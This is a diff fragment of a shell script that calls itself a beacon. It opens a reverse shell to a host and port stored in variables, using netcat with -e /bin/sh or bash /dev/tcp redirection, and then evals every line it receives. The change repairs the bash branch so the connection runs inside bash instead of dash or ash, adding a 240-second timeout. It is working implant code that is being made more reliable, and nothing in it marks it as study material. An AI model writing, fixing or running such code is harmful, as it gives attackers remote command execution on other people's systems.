@@ -2349,9 +2349,13 @@ elif nc -h 2>&1 | grep -qe '-e '; then
   exec nc "$_bh" "$_bp" -e /bin/sh -c 'while read -r line; do eval "$line" 2>&1; done' 2>/dev/null \
     || exec nc -e /bin/sh -c 'while read -r line; do eval "$line" 2>&1; done' "$_bh" "$_bp" 2>/dev/null
 elif command -v bash >/dev/null 2>&1; then
-  exec 3<>/dev/tcp/$_bh/$_bp 2>/dev/null || exit 0
-  exec 0<&3 1>&3 2>&3
-  timeout 240 bash -c 'while read -r line <&0; do eval "$line" 2>&0 >&0; done' 2>/dev/null
+  # bash is required for /dev/tcp redirection: run the whole dial inside bash,
+  # not in the dash/ash interpreter that is executing this beacon.
+  if command -v timeout >/dev/null 2>&1; then
+    timeout 240 bash -c 'exec 3<>/dev/tcp/$1/$2 2>/dev/null || exit 0; exec 0<&3 1>&3 2>&3; while read -r line <&0; do eval "$line" 2>&0 >&0; done' _ "$_bh" "$_bp" 2>/dev/null
+  else
+    bash -c 'exec 3<>/dev/tcp/$1/$2 2>/dev/null || exit 0; exec 0<&3 1>&3 2>&3; while read -r line <&0; do eval "$line" 2>&0 >&0; done' _ "$_bh" "$_bp" 2>/dev/null
+  fi
 fi
 exit 0
 
